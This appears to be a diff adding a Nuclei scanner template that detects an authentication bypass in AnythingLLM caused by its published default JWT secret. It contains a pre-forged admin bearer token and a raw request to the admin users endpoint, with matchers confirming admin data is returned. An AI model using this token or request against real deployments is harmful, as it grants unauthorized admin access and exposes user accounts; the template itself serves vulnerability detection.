@@ -1,0 +1,54 @@
+id: anythingllm-default-jwt-admin
+name: AnythingLLM - Admin Authentication Bypass (Default JWT Secret)
+author: Hebing123
+severity: critical
+description: AnythingLLM publishes the placeholder JWT secret "my-random-string-for-seeding" in server/.env.example and in the official Kubernetes manifest. In multi-user mode the server verifies HS256 tokens with this unchanged secret and loads the user from the id claim without any further credential check. An unauthenticated attacker can therefore forge a token for id 1, the first user created in multi-user mode, and access admin-only APIs such as /api/admin/users.
+tags:
+- anythingllm
+- default-jwt
+- jwt
+- auth-bypass
+- admin
+- misconfig
+- vuln
+- nuclei
+references:
+- https://github.com/advisories/GHSA-jq5j-fpc7-wcmf
+- https://github.com/Hebing123/cve/issues/99
+- https://github.com/Mintplex-Labs/anything-llm/blob/v1.20.0/server/.env.example#L2
+- https://github.com/Mintplex-Labs/anything-llm/blob/v1.20.0/cloud-deployments/k8/manifest.yaml#L157-L158
+info:
+  cwe-id: CWE-798
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiaWF0IjoxNzgwMDAwMDAwfQ.cyGf3dTLTxD9mtPa9otr3ON4PGnXg_OZLdDutneLlrg
+requests:
+- raw:
+  - 'GET /api/admin/users HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: application/json
+
+    Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiaWF0IjoxNzgwMDAwMDAwfQ.cyGf3dTLTxD9mtPa9otr3ON4PGnXg_OZLdDutneLlrg
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"users":['
+    - '"id":1,'
+    - '"role":"admin"'
+    - '"username":"'
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/json")
+  - type: status
+    status:
+    - 200
